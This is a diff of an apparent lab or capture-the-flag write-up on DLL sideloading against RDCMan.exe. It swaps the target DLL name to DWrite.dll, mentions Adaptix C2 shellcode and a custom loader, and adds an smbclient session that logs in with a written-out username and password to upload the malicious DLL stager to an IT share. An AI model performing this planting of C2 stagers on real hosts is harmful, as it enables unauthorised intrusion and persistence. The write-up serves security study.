@@ -208,7 +208,7 @@ I can also get AI to pull the list for me:
 
 ![](Pasted%20image%2020261231180956.png)
 
-I will target `DWord.dll` since this is also not a known DLL so it wont load the legit one from the cache
+I will target `DWrite.dll` since this is also not a known DLL so it wont load the legit one from the cache
 
 So to do this ill spin up Adaptix C2 and get a listener started, then ill generate some shellcode
 
@@ -227,5 +227,26 @@ Ill start the web server
 
 Ill run my custom loader script, with a proxy export
 
+```python
+❯❯❯ smbclient //sideload.hsm/IT -U 'jade.moreno'%'Winter2026'
+Try "help" to get a list of possible commands.
+smb: \> put DWrite.dll 
+putting file DWrite.dll as \DWrite.dll (1.9 kB/s) (average 1.9 kB/s)
+smb: \> ls
+  .                                   D        0  Thu Dec 31 22:35:56 2026
+  ..                                DHS        0  Fri Jan  9 20:05:55 2026
+  DWrite.dll                          A    14848  Thu Dec 31 22:35:56 2026
+  Eula.txt                            A     7490  Wed Jan  7 20:28:49 2026
+  notes.txt                           A       72  Mon Jan 12 01:46:30 2026
+  Penetration Test Results.pdf        A   100504  Wed Apr  1 20:14:54 2026
+  RDCMan.exe                          A 68646272  Wed Jan  7 20:28:49 2026
+
+		7731967 blocks of size 4096. 1470700 blocks available
+smb: \> 
 ```
+
+Ill plant the dll stager
+
+```python
+
 ```
